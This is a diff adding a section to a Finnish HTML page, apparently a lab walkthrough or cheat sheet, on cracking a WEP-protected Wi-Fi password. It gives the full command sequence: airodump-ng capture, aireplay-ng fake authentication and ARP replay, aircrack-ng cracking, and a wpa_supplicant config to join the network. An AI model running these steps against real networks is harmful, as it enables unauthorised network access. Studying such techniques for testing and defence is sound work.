@@ -192,6 +192,28 @@ sudo dhclient -v wlan2</code></pre>
     <li>Tarkastele lomakkeen käyttäjätunnusta ja salasanaa.</li>
 </ol>
 
+<p><strong>Jos pitää murtaa WEP-suojatun verkon salasana</strong></p>
+
+<p>Käynnistä liikenteen tallennus.</p>
+
+<pre><code>sudo airodump-ng -c 1 --bssid F0:9F:C2:AA:19:29 -w wifi-old wlan0mon</code></pre>
+
+<p>Generoi liikennettä.</p>
+
+<pre><code>sudo aireplay-ng -1 3600 -q  10 -a F0:9F:C2:AA:19:29 wlan0mon</code></pre>
+
+<pre><code>sudo aireplay-ng --arpreplay -b F0:9F:C2:AA:19:29 -h BA:49:A9:53:A1:8C wlan0mon</code></pre>
+
+<p>Käynnistä aircrack.</p>
+
+<pre><code>sudo aircrack-ng wifi-old-01.cap</code></pre>
+
+<p>Luo conffitiedosto.</p>
+
+<pre><code>network={ssid="wifi-old" key_mgmt=NONE wep_key0=$PASSWORD wep_tx_keyidx=0}</code></pre>
+
+<p>Yhdistä WEP-verkkoon.</p>
+
 <p><a href="index.html">Takaisin etusivulle</a></p>
 
 </body>
